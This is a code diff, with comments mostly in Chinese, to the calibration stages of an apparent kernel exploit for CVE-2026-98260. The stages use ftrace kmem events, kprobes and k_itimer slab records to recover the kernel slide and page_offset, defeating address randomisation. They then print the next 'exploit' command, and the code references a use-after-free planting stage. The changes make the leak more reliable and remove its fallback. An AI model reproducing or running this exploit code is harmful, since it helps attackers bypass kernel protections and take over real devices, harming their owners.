@@ -102,14 +102,33 @@ static int trigger_cmd(const char *text)
  * Trigger one rss_stat so the enable_event trigger attached to it takes effect.
  * Consistent with capture_site.sh / calib.sh: rss_stat stays enabled across the whole capture window,
  * and is disabled by calib_disarm() after capture (uaf_plant.c's kick_rss disables it right after kicking).
+ *
+ * 只 touch 一页是不够的：mm/memory.c 的 rss_stat_throttled() 每
+ * TASK_RSS_EVENTS_THRESH(=64) 次才放行一次 tracepoint，单页只把计数 +1，
+ * 命中率约 1/64。calib_a 靠后面几千次 timer 创建把计数推过阈值，所以侥幸能成；
+ * calibrate-b 的 kprobe 窗口里只有 4096 个 timer，一旦触发器没被消费，
+ * mm_page_alloc 整个窗口都是 disabled，最后就是 order1_pfns=0。
+ * 一次 touch 512 页必跨阈值；低内存时逐级降档 512 -> 128 -> 16。
  */
+#define KICK_RSS_PAGES 512U
+
 static void kick_rss(void)
 {
-	unsigned char *page = mmap(NULL, 4096, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
-	if (page != MAP_FAILED) {
-		((volatile unsigned char *)page)[0] = 1;
-		munmap(page, 4096);
+	static const unsigned steps[] = { KICK_RSS_PAGES, 128U, 16U };
+	size_t s;
+
+	for (s = 0; s < sizeof(steps) / sizeof(steps[0]); s++) {
+		size_t len = (size_t)steps[s] * 4096u, i;
+		volatile unsigned char *page = mmap(NULL, len, PROT_READ | PROT_WRITE,
+						   MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+		if (page == MAP_FAILED)
+			continue;
+		for (i = 0; i < len; i += 4096u)
+			page[i] = 1;
+		munmap((void *)page, len);
+		return;
 	}
+	fprintf(stdout, "[config] warn: kick_rss mmap failed, rss_stat may not fire\n");
 }
 
 static void set_buffer_kb(const char *value)
@@ -138,19 +157,128 @@ static void set_buffer_kb(const char *value)
  * Prefer the direct write to events/kmem/<name>/enable; keep the trigger only
  * as a fallback for ROMs that refuse the direct write.
  */
-static int arm_kmem_event(const char *name)
+/*
+ * 把 events/kmem/<name>/enable 读回来。写入成功不等于生效：
+ *   1   = 真正在记录
+ *   0   = disabled
+ *   X   = soft-disabled（被 enable_event 触发器软关过）
+ *   +   = soft mode
+ * 只有 "1" 才算 armed。原实现只检查 write() 返回值，ROM 上经常是
+ * "写成功但事件没开"，最后只看到 order1_pfns=0，无法区分是哪一种失败。
+ */
+static int read_enable(const char *name, char *buf, size_t len)
 {
 	char path[192];
+	int fd;
+	ssize_t n;
+
+	if (!buf || len < 2)
+		return -1;
+	buf[0] = '?';
+	buf[1] = '\0';
+	snprintf(path, sizeof(path), TRACE "/events/kmem/%s/enable", name);
+	fd = open(path, O_RDONLY | O_CLOEXEC);
+	if (fd < 0)
+		return -1;
+	n = read(fd, buf, len - 1);
+	close(fd);
+	if (n <= 0)
+		return -1;
+	buf[n] = '\0';
+	buf[strcspn(buf, "\r\n")] = '\0';
+	return 0;
+}
+
+static int enable_is_live(const char *v)
+{
+	return v[0] == '1' && v[1] == '\0';
+}
+
+static int arm_kmem_event(const char *name)
+{
+	char path[192], v[16];
+	int err, werr;
 
 	snprintf(path, sizeof(path), TRACE "/events/kmem/%s/enable", name);
-	if (!write_file(path, "1\n")) {
-		fprintf(stdout, "[config] armed %s directly\n", name);
+	errno = 0;
+	err = write_file(path, "1\n");
+	werr = errno;
+	(void)read_enable(name, v, sizeof(v));
+	if (!err && enable_is_live(v)) {
+		fprintf(stdout, "[config] armed %s directly (enable=%s)\n", name, v);
 		return 0;
 	}
-	snprintf(path, sizeof(path), "enable_event:kmem:%s\n", name);
-	if (!trigger_cmd(path))
+	if (!err && v[0] == '?') {
+		/*
+		 * 直写成功但 enable 节点读不回来（只写/只读权限分离的 ROM）。
+		 * 旧实现这里就是直接返回 0，后续阶段各自有"记录数"判据，
+		 * 不能因为"无法验证"就中止，否则会掐死原本能跑的机器。
+		 */
+		fprintf(stdout, "[config] armed %s directly (enable node unreadable, unverified)\n", name);
 		return 0;
-	return -1;
+	}
+	fprintf(stdout, "[config] direct arm %s %s%s%s (enable=%s), fallback to rss_stat trigger\n",
+		name, err ? "failed" : "did not stick",
+		err ? ", " : "", err ? strerror(werr ? werr : EIO) : "", v);
+
+	snprintf(path, sizeof(path), "enable_event:kmem:%s\n", name);
+	if (trigger_cmd(path)) {
+		fprintf(stderr, "[config] error: cannot install enable_event:kmem:%s (%s)\n",
+			name, strerror(errno));
+		return -1;
+	}
+	/* 触发器只在 rss_stat 真正 emit 时执行，所以这里必须先开 rss_stat 再 kick；
+	 * 调用方随后还会再写一次 rss_stat=1，重复写是幂等的。 */
+	if (write_file(TRACE "/events/kmem/rss_stat/enable", "1\n"))
+		fprintf(stdout, "[config] warn: cannot enable kmem/rss_stat for trigger\n");
+	kick_rss();
+	(void)read_enable(name, v, sizeof(v));
+	if (v[0] == '?') {
+		/*
+		 * enable 节点不可读写，只有 trigger 可写：部分 6.6 ROM 就是这样，
+		 * 旧实现也是装完 trigger 就往下走。真实判据交给调用方
+		 * （calib_a 的 k_itimer 记录数 / calib_b 的自检），这里只报告。
+		 */
+		fprintf(stdout,
+			"[config] armed %s via rss_stat trigger (enable node unreadable, unverified)\n",
+			name);
+		return 0;
+	}
+	if (!enable_is_live(v)) {
+		/*
+		 * 读得到但还是没开：触发器要等 rss_stat 真正 emit。这里不中止，
+		 * 保持旧行为（触发器挂着，窗口内总会命中），仅提示。
+		 */
+		fprintf(stdout,
+			"[config] warn: %s not live yet after trigger (enable=%s), "
+			"trigger stays armed\n", name, v);
+		return 0;
+	}
+	fprintf(stdout, "[config] armed %s via rss_stat trigger (enable=%s)\n", name, v);
+	return 0;
+}
+
+/*
+ * 直写 enable 在 soft-mode 残留时会"假成功"：enable 文件照样读 1，
+ * 但事件其实不记录（uaf_plant.c 的 report_arm 注释里踩过这个坑）。
+ * 自检失败时强制装一次 trigger 再试，避免把这种情况误判成 ROM 不支持。
+ */
+static int force_trigger_arm(const char *name)
+{
+	char path[192], v[16];
+
+	snprintf(path, sizeof(path), "enable_event:kmem:%s\n", name);
+	if (trigger_cmd(path))
+		return -1;
+	if (write_file(TRACE "/events/kmem/rss_stat/enable", "1\n"))
+		return -1;
+	kick_rss();
+	(void)read_enable(name, v, sizeof(v));
+	/* 返回值只表示 trigger 是否装上；生效与否由调用方的记录数自检判定 */
+	if (!enable_is_live(v))
+		fprintf(stdout, "[config] note: %s enable=%s after trigger, rely on record count\n",
+			name, v);
+	return 0;
 }
 
 static void calib_disarm(void)
@@ -173,31 +301,15 @@ static uint64_t now_ms(void)
 }
 
 /*
- * 结果直接打印到终端，不再落盘：等号框便于在滚屏里定位，框宽按最长一行
- * 自适应，最后一行 NEXT 是可以整行复制执行的下一条命令。
+ * 结果直接打印到终端，不再落盘：最后一行 NEXT 是可以整行复制执行的下一条命令。
  */
-#define RULE_MAX 78	/* 框宽上限：长 next 命令不再把等号线拉满整屏 */
-
 static void print_result_block(const char *title, const char *const *lines, size_t n)
 {
-	char bar[RULE_MAX + 1];
-	size_t width = strlen(title) + 4;
 	size_t i;
 
-	for (i = 0; i < n; i++) {
-		size_t len = strlen(lines[i]) + 2;
-		if (len > width)
-			width = len;
-	}
-	if (width > RULE_MAX)
-		width = RULE_MAX;
-	memset(bar, '=', width);
-	bar[width] = '\0';
-
-	printf("\n%s\n  %s\n%s\n", bar, title, bar);
+	printf("  %s\n", title);
 	for (i = 0; i < n; i++)
 		printf("  %s\n", lines[i]);
-	printf("%s\n\n", bar);
 	fflush(stdout);
 }
 
@@ -207,9 +319,6 @@ static void print_result_block(const char *title, const char *const *lines, size
  */
 static uint64_t g_last_slide;
 static int g_last_slide_valid;
-static uint64_t g_last_page_offset;
-static int g_last_page_offset_fallback;
-
 uint64_t calib_last_slide(void)
 {
 	return g_last_slide;
@@ -224,21 +333,11 @@ int calib_last_slide_valid(void)
 	return g_last_slide_valid;
 }
 
-uint64_t calib_last_page_offset(void)
-{
-	return g_last_page_offset;
-}
-
-int calib_last_page_offset_fallback(void)
-{
-	return g_last_page_offset_fallback;
-}
-
 /* calibrate-a 的醒目输出：slide + 下一条命令 */
 static void report_slide(uint64_t slide)
 {
 	char slide_line[64], text_line[96], next_line[512];
-	const char *lines[4];
+	const char *lines[3];
 
 	g_last_slide = slide;
 	g_last_slide_valid = 1;
@@ -251,44 +350,33 @@ static void report_slide(uint64_t slide)
 		 g_prog_path, (unsigned long long)slide);
 	lines[0] = slide_line;
 	lines[1] = text_line;
-	lines[2] = "";
-	lines[3] = next_line;
-	print_result_block("CVE-2026-98260 calibrate-a OK", lines, 4);
+	lines[2] = next_line;
+	print_result_block("CVE-2026-98260 calibrate-a OK", lines, 3);
 }
 
-/* calibrate-b 的醒目输出：page_offset + 下一条命令（fallback 时明确标注不可靠） */
+/* calibrate-b 的醒目输出：page_offset + 下一条命令 */
 static void report_page_offset(uint64_t base, uint64_t score, size_t total,
-			       const char *slide_str, int fallback)
+			       const char *slide_str)
 {
 	char base_line[64], score_line[96], next_line[640];
 	char score_text[64];
-	const char *lines[4];
+	const char *lines[3];
 
-	g_last_page_offset = base;
-	g_last_page_offset_fallback = fallback;
-
-	if (fallback)
-		snprintf(score_text, sizeof(score_text), "n/a (fallback)");
-	else
-		snprintf(score_text, sizeof(score_text), "%llu/%zu",
-			 (unsigned long long)score, total);
+	snprintf(score_text, sizeof(score_text), "%llu/%zu",
+		 (unsigned long long)score, total);
 
 	snprintf(base_line, sizeof(base_line), "page_offset = 0x%llx",
 		 (unsigned long long)base);
 	snprintf(score_line, sizeof(score_line), "score       = %s", score_text);
 	snprintf(next_line, sizeof(next_line),
-		 "next: %s exploit --slide %s --page-offset 0x%llx --daemon-exit",
+		 "next: %s exploit --slide %s --daemon-exit",
 		 g_prog_path,
-		 slide_str ? slide_str : "<calibrate-a 打印的 slide>",
-		 (unsigned long long)base);
+		 slide_str ? slide_str : "<calibrate-a 打印的 slide>");
 
 	lines[0] = base_line;
 	lines[1] = score_line;
-	lines[2] = "";
-	lines[3] = next_line;
-	print_result_block(fallback
-		? "CVE-2026-98260 calibrate-b FALLBACK (profile 默认值, 不可靠)"
-		: "CVE-2026-98260 calibrate-b OK", lines, 4);
+	lines[2] = next_line;
+	print_result_block("CVE-2026-98260 calibrate-b OK", lines, 3);
 }
 
 /* -------------------------------------------------- raw trace capture (equivalent to: timeout N dd) */
@@ -555,6 +643,10 @@ int calib_a_main(int argc, char **argv)
 	fprintf(stdout, "[calib_a] captured raw=%zu bytes\n", sink.len);
 
 	sites = calib_scan_kitimer(sink.buf, sink.len, 0, 1, 0, sizes, n_sizes, &n_sites);
+	if (n_sites)
+		fprintf(stdout, "[calib_a] kmem record layout: %s\n",
+			calib_kmem_layout == 1 ? "6.13+ (__data_loc name)" :
+			"<=6.12 (no name field)");
 	if (!sites || !n_sites) {
 		fprintf(stdout, "[calib_a] error: no k_itimer records found (multi-size probe)\n");
 		goto out;
@@ -650,6 +742,57 @@ static int collect_order1_pfns(uint64_t **out, size_t *out_n)
 	return 0;
 }
 
+/* 数一下文本窗口里的 mm_page_alloc 记录（顺便统计 order=1 的条数） */
+static size_t count_page_alloc(size_t *n_order1)
+{
+	FILE *f = fopen(TRACE "/trace", "r");
+	char line[1024];
+	size_t n = 0, n1 = 0;
+
+	if (n_order1)
+		*n_order1 = 0;
+	if (!f)
+		return 0;
+	while (fgets(line, sizeof(line), f)) {
+		char *p;
+		if (!strstr(line, "mm_page_alloc:"))
+			continue;
+		n++;
+		p = strstr(line, "order=1");
+		if (p && !(p[7] >= '0' && p[7] <= '9'))
+			n1++;
+	}
+	fclose(f);
+	if (n_order1)
+		*n_order1 = n1;
+	return n;
+}
+
+/*
+ * 在花掉 4096 个 timer 之前，先证明 mm_page_alloc 真的会落记录。
+ *
+ * 512 页的 kick_rss 只产生 order-0 分配，但足以区分两种完全不同的失败：
+ *   - 窗口里一条 mm_page_alloc 都没有  -> 事件没开（arm 失败 / ROM 禁用）
+ *   - 有 order-0、没有 order-1          -> 事件是好的，只是这批 timer 复用了
+ *                                          cache 里的空闲对象，没新页
+ * 返回 0 = 记录正常；-1 = 窗口内一条都没有（调用方应直接报错退出）。
+ */
+static int page_alloc_selftest(size_t *n_all, size_t *n_1)
+{
+	*n_all = 0;
+	*n_1 = 0;
+	(void)write_file(TRACE "/tracing_on", "0\n");
+	if (truncate_file(TRACE "/trace"))
+		return -1;
+	if (write_file(TRACE "/tracing_on", "1\n"))
+		return -1;
+	kick_rss();
+	usleep(20000);
+	(void)write_file(TRACE "/tracing_on", "0\n");
+	*n_all = count_page_alloc(n_1);
+	return *n_all ? 0 : -1;
+}
+
 /* resolve slide from the command line only: --slide <hex> */
 static int resolve_slide(int argc, char **argv, uint64_t *out)
 {
@@ -670,11 +813,9 @@ int calib_b_main(int argc, char **argv)
 		/* nezha 方法：timer 指针用 kprobe do_timer_create+<off> 读 %x19 批量获取，
 		 * 不再解析 raw trace；order-1 PFN 仍从 mm_page_alloc 文本 trace 读，
 		 * page_offset 求解逻辑（calib_pages_from_ptrs + calib_solve_lmap）不变。 */
-		const struct kernel_offsets *ko = kernel_table_get();
-		const uint64_t k_default = ko ? ko->page_offset
-					      : UINT64_C(0xffffff7f80000000);
 		uint64_t *k_ptrs = NULL, *k_pfns = NULL, *k_pages = NULL;
 		size_t k_n_ptrs = 0, k_n_pfns = 0, k_n_pages = 0;
+		size_t k_st_all = 0, k_st_1 = 0;
 		uint64_t k_base = 0, k_score = 0;
 		int k_probe_n = 4096;
 		int k_got = 0;
@@ -689,6 +830,7 @@ int calib_b_main(int argc, char **argv)
 		truncate_file(TRACE "/trace");
 		if (arm_kmem_event("mm_page_alloc")) {
 			fprintf(stderr, "[calib_b] error: cannot arm mm_page_alloc\n");
+			calib_disarm();
 			return 1;
 		}
 		if (write_file(TRACE "/events/kmem/rss_stat/enable", "1\n")) {
@@ -696,7 +838,27 @@ int calib_b_main(int argc, char **argv)
 			calib_disarm();
 			return 1;
 		}
-		kick_rss();
+		/*
+		 * 自检：先确认这一窗口真的会落 mm_page_alloc，再花 4096 个 timer。
+		 * 原来的写法是"arm 完直接建 timer、读完再报 insufficient samples"，
+		 * 事件没开时白白建 4096 个 timer，而且错误信息完全指错方向。
+		 */
+		if (page_alloc_selftest(&k_st_all, &k_st_1)) {
+			/* soft-mode 残留时自检会失败：强制装一次 trigger 再自检 */
+			(void)force_trigger_arm("mm_page_alloc");
+			if (page_alloc_selftest(&k_st_all, &k_st_1)) {
+				char v[16];
+				(void)read_enable("mm_page_alloc", v, sizeof(v));
+				fprintf(stderr,
+					"[calib_b] error: mm_page_alloc is not recording "
+					"(enable=%s, %zu records after %u page faults)\n",
+					v, k_st_all, KICK_RSS_PAGES);
+				calib_disarm();
+				return 1;
+			}
+		}
+		fprintf(stdout, "[calib_b] selftest: page_alloc=%zu (order1=%zu)\n",
+			k_st_all, k_st_1);
 		truncate_file(TRACE "/trace");
 
 		k_ptrs = malloc((size_t)k_probe_n * sizeof(uint64_t));
@@ -732,23 +894,36 @@ int calib_b_main(int argc, char **argv)
 		fprintf(stdout, "[calib_b] k_itimer=%zu slab_pages=%zu\n",
 			k_n_ptrs, k_n_pages);
 
-		if (!k_n_pages || !k_n_pfns) {
-			fprintf(stderr, "[calib_b] error: insufficient samples\n");
-			goto kprobe_fallback;
+		if (!k_n_pages) {
+			fprintf(stderr,
+				"[calib_b] error: no k_itimer slab page decoded (%zu ptrs)\n",
+				k_n_ptrs);
+			goto kprobe_fail;
+		}
+		if (!k_n_pfns) {
+			/*
+			 * 事件本身是活的（上面的自检已经证明），窗口里却没有 order=1：
+			 * 多半是这批 timer 复用了 cache 里的空闲对象（上一轮 timer_delete
+			 * 留下的），一次新 slab 都没分配。加大数量再试一次即可。
+			 */
+			fprintf(stderr,
+				"[calib_b] error: no order-1 mm_page_alloc in window "
+				"(event live, %zu page_alloc records); retry with --probe-n %d\n",
+				count_page_alloc(NULL), k_probe_n * 2);
+			goto kprobe_fail;
 		}
 		k_base = calib_solve_lmap(k_pages, k_n_pages, k_pfns, k_n_pfns, &k_score);
 		if (!k_score) {
 			fprintf(stderr, "[calib_b] error: no candidate base hits the order-1 set\n");
-			goto kprobe_fallback;
+			goto kprobe_fail;
 		}
 
-		report_page_offset(k_base, k_score, k_n_pages, NULL, 0);
+		report_page_offset(k_base, k_score, k_n_pages, NULL);
 		free(k_pages); free(k_ptrs); free(k_pfns);
 		fprintf(stdout, "[calib_b] done\n");
 		return 0;
 
-kprobe_fallback:
-		report_page_offset(k_default, 0, 0, NULL, 1);
+kprobe_fail:
 		free(k_pages); free(k_ptrs); free(k_pfns);
 		return 1;
 	}
@@ -762,8 +937,6 @@ kprobe_fallback:
 		if (!dup) sizes[n_sizes++] = d;
 	}
 	uint64_t timer_link = o ? o->timer_link : 0;
-	uint64_t page_offset_default = o ? o->page_offset
-					 : UINT64_C(0xffffff7f80000000);
 	uint64_t slide = 0, site_link, best_base = 0, best_score = 0;
 	struct raw_sink sink;
 	const char *paths[MAX_CPU_RAW];
@@ -771,6 +944,7 @@ kprobe_fallback:
 	int npaths = 0, cpu;
 	uint64_t *ptrs = NULL, *pfns = NULL, *pages = NULL;
 	size_t n_ptrs = 0, n_pfns = 0, n_pages = 0;
+	size_t st_all = 0, st_1 = 0, w_all = 0;
 	char n_str[32], hold_str[32];
 	char *probe_argv[4];
 	int i;
@@ -803,6 +977,7 @@ kprobe_fallback:
 	if (arm_kmem_event("kmem_cache_alloc") ||
 	    arm_kmem_event("mm_page_alloc")) {
 		fprintf(stderr, "[calib_b] error: cannot arm kmem_cache_alloc / mm_page_alloc\n");
+		calib_disarm();
 		return 1;
 	}
 	if (write_file(TRACE "/events/kmem/rss_stat/enable", "1\n")) {
@@ -810,7 +985,20 @@ kprobe_fallback:
 		calib_disarm();
 		return 1;
 	}
-	kick_rss();
+	if (page_alloc_selftest(&st_all, &st_1)) {
+		(void)force_trigger_arm("mm_page_alloc");
+		if (page_alloc_selftest(&st_all, &st_1)) {
+			char v[16];
+			(void)read_enable("mm_page_alloc", v, sizeof(v));
+			fprintf(stderr,
+				"[calib_b] error: mm_page_alloc is not recording "
+				"(enable=%s, %zu records after %u page faults)\n",
+				v, st_all, KICK_RSS_PAGES);
+			calib_disarm();
+			return 1;
+		}
+	}
+	fprintf(stdout, "[calib_b] selftest: page_alloc=%zu (order1=%zu)\n", st_all, st_1);
 	truncate_file(TRACE "/trace");
 	write_file(TRACE "/tracing_on", "1\n");
 
@@ -829,6 +1017,8 @@ kprobe_fallback:
 		return 1;
 	}
 	fprintf(stdout, "[calib_b] order1_pfns=%zu\n", n_pfns);
+	/* 必须在 capture_raw() 消费 ring 之前统计，否则文本 trace 已经空了 */
+	w_all = count_page_alloc(NULL);
 
 	/* k_itimer virtual addresses come from each CPU's raw pipe, captured concurrently (probe may run on any CPU) */
 	for (cpu = 0; cpu < MAX_CPU_RAW; cpu++) {
@@ -850,32 +1040,40 @@ kprobe_fallback:
 	ptrs = calib_scan_kitimer(sink.buf, sink.len, site_link, 0, 1, sizes, n_sizes, &n_ptrs);
 	if (!ptrs || !n_ptrs) {
 		fprintf(stderr, "[calib_b] error: no matching k_itimer records (slide may be wrong)\n");
-		goto fallback;
+		goto fail;
 	}
 
 	/* dedupe + take slab pages aligned to 8K (order-1 = 2 pages = 8KB) */
 	pages = malloc(n_ptrs * sizeof(uint64_t));
 	if (!pages)
-		goto fallback;
+		goto fail;
 	n_pages = calib_pages_from_ptrs(ptrs, n_ptrs, pages);
 	fprintf(stdout, "[calib_b] k_itimer=%zu slab_pages=%zu\n", n_ptrs, n_pages);
 
-	if (!n_pages || !n_pfns) {
-		fprintf(stderr, "[calib_b] error: insufficient samples\n");
-		goto fallback;
+	if (!n_pages) {
+		fprintf(stderr, "[calib_b] error: no k_itimer slab page decoded (%zu ptrs)\n",
+			n_ptrs);
+		goto fail;
+	}
+	if (!n_pfns) {
+		fprintf(stderr,
+			"[calib_b] error: no order-1 mm_page_alloc in window "
+			"(event live, %zu page_alloc records); retry with --probe-n %d\n",
+			w_all, atoi(n_str) * 2);
+		goto fail;
 	}
 
 	best_base = calib_solve_lmap(pages, n_pages, pfns, n_pfns, &best_score);
 	if (!best_score) {
 		fprintf(stderr, "[calib_b] error: no candidate base hits the order-1 set\n");
-		goto fallback;
+		goto fail;
 	}
 
 	{
 		char slide_str[32];
 		snprintf(slide_str, sizeof(slide_str), "0x%llx",
 			 (unsigned long long)slide);
-		report_page_offset(best_base, best_score, n_pages, slide_str, 0);
+		report_page_offset(best_base, best_score, n_pages, slide_str);
 	}
 	free(pages);
 	free(ptrs);
@@ -884,13 +1082,7 @@ kprobe_fallback:
 	fprintf(stdout, "[calib_b] done\n");
 	return 0;
 
-fallback:
-	{
-		char slide_str[32];
-		snprintf(slide_str, sizeof(slide_str), "0x%llx",
-			 (unsigned long long)slide);
-		report_page_offset(page_offset_default, 0, 0, slide_str, 1);
-	}
+fail:
 	free(pages);
 	free(ptrs);
 	free(pfns);
